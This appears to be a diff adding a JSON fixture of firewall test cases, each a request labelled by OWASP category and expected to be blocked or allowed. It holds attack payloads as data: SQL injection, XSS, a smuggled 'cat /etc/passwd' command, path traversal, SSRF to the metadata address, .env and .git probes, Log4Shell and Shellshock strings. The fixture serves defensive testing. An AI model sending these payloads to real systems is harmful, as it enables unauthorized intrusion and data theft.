@@ -1,0 +1,21 @@
+[
+  { "case": "sqli-union", "category": "A05 Injection", "path": "/?id=1%20UNION%20SELECT%20null", "expect": "blocked" },
+  { "case": "sqli-tautology", "category": "A05 Injection", "path": "/?id=1'%20OR%20'1'='1", "expect": "blocked" },
+  { "case": "xss-script", "category": "A05 Injection", "path": "/?q=%3Cscript%3Ealert(1)%3C/script%3E", "expect": "blocked" },
+  { "case": "xss-handler", "category": "A05 Injection", "path": "/?q=%3Cimg%20src=x%20onerror=alert(1)%3E" },
+  { "case": "command", "category": "A05 Injection", "path": "/?q=;cat%20/etc/passwd", "expect": "blocked" },
+  { "case": "template", "category": "A05 Injection", "path": "/?q=%7B%7B7*7%7D%7D" },
+  { "case": "sqli-cookie", "category": "A05 Injection", "path": "/", "headers": { "Cookie": "id=1' OR '1'='1" } },
+  { "case": "traversal", "category": "A01 Broken Access Control", "path": "/?file=../../secret", "expect": "blocked" },
+  { "case": "ssrf-metadata", "category": "A01 Broken Access Control", "path": "/?url=http://169.254.169.254/latest/meta-data/" },
+  { "case": "git-config", "category": "A02 Security Misconfiguration", "path": "/.git/config", "expect": "blocked" },
+  { "case": "env-file", "category": "A02 Security Misconfiguration", "path": "/.env", "expect": "blocked" },
+  { "case": "method-delete", "category": "A02 Security Misconfiguration", "path": "/", "method": "DELETE", "expect": "blocked" },
+  { "case": "wordpress-login", "category": "A07 Authentication Failures", "path": "/wp-login.php", "expect": "blocked" },
+  { "case": "log4shell-query", "category": "A03 Software Supply Chain Failures", "path": "/?q=$%7Bjndi:ldap://example.invalid/a%7D", "expect": "blocked" },
+  { "case": "log4shell-header", "category": "A03 Software Supply Chain Failures", "path": "/", "headers": { "X-Api-Version": "${jndi:ldap://example.invalid/a}" } },
+  { "case": "shellshock-header", "category": "A03 Software Supply Chain Failures", "path": "/", "headers": { "X-Test": "() { :;}; echo test" } },
+  { "case": "normal-home", "category": "Normal traffic", "path": "/", "expect": "allowed" },
+  { "case": "normal-campaign-link", "category": "Normal traffic", "path": "/?utm_source=linkedin&utm_medium=social", "expect": "allowed" },
+  { "case": "normal-security-txt", "category": "Normal traffic", "path": "/.well-known/security.txt", "expect": "allowed" }
+]
